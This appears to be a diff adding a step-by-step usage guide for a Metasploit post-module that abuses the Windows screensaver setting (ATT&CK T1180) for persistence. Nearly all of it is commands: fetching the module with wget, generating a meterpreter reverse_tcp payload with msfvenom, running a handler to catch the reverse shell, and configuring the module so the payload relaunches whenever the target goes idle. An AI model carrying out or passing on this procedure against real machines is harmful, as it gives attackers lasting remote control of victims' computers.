@@ -1,0 +1,95 @@
+## SCRNSAVE.EXE mitre ATT&CK T1180 User-Land Persistence
+
+<br /><br />
+  
+- download metasploit post-module
+
+      wget https://raw.githubusercontent.com/r00t-3xp10it/msf-auxiliarys/master/windows/hijack/SCRNSAVE_T1180_persistence.rb
+  
+  
+- copy module to metasploit databse
+
+      path=$(locate modules/post/windows/escalate | grep -v '\doc' | grep -v '\documentation' | head -n 1)
+      sudo cp SCRNSAVE_T1180_persistence.rb $path/SCRNSAVE_T1180_persistence.rb
+  
+  
+- start postgresql
+
+      sudo service postgresql start
+  
+  
+- rebuild msfdb database
+
+      sudo msfdb reinit
+  
+  
+- reload SCRNSAVE_T1180_persistence into msfdb
+
+      sudo msfconsole -x 'db_status;reload_all;exit -y'
+   
+   
+- Build payload to test post-module (remmenber to input your ip adrress into LHOST=)
+
+      sudo msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.11 LPORT=666 -f exe -o binary.exe
+  
+  
+- start one multi-handler to recive the connection back (remmenber to input your ip adrress into LHOST=)
+
+      sudo msfconsole -q -x 'use exploit/multi/handler; set payload windows/meterpreter/reverse_tcp; set LHOST 192.168.1.11; set LPORT 666; exploit'
+  
+- copy binary.exe to target windows machine.. and execute it..<br />
+
+      Im going to copy mine to: C:\Users\pedro\Desktop\binary.exe
+
+<br /><br /><br />
+
+  ####################################### TEST POST-MODULE #######################################
+  
+## WARNING: We need to use allways double 'backslash' when setting windows paths.
+
+      Example: set APPL_PATH C:\\Users\\pedro\\Desktop\\binary.exe
+
+<br />
+  
+- load post-module and config it
+
+      meterpreter > background
+      msf5 exploit(multi/handler) > search T1180
+      msf5 exploit(multi/handler) > use post/windows/escalate/SCRNSAVE_T1180_persistence
+      msf5 post(windows/escalate/SCRNSAVE_T1180_persistence) > info
+      msf5 post(windows/escalate/SCRNSAVE_T1180_persistence) > set LOOT_FOLDER /root
+      msf5 post(windows/escalate/SCRNSAVE_T1180_persistence) > set APPL_PATH C:\\Users\\pedro\\Desktop\\binary.exe
+      msf5 post(windows/escalate/SCRNSAVE_T1180_persistence) > set LOG_OFF true
+      msf5 post(windows/escalate/SCRNSAVE_T1180_persistence) > exploit
+  
+  
+<br />
+
+## WARNING: Target system needs to reboot for the changes take effect ..
+
+      My module should logoff target system, at that time we will lost our meterpreter session.
+
+<br />
+
+  ## run multi-handler again to recibe the connection back when target system logon.
+  msf5 post(windows/escalate/SCRNSAVE_T1180_persistence) > back
+  msf5 > use exploit/multi/handler
+  msf5 exploit(multi/handler) > set payload windows/meterpreter/reverse_tcp
+  msf5 exploit(multi/handler) > set lhost 192.168.1.11
+  msf5 exploit(multi/handler) > set lport 666
+  msf5 exploit(multi/handler) > exploit
+  
+  
+  ## logon into target machine and wait 10 sec to trigger binary.exe
+  # My module should have 'persisted' binary.exe into screensave application
+  # that will execute everytime target gets 10 sec of inactivity ..
+
+
+  ## to revert target registry to default values ..
+  meterpreter > resourse /root/revert_jDfto.rc
+
+
+  ## WARNING: the target needs to reboot system for changes take effect ..
+
+
+_EOF
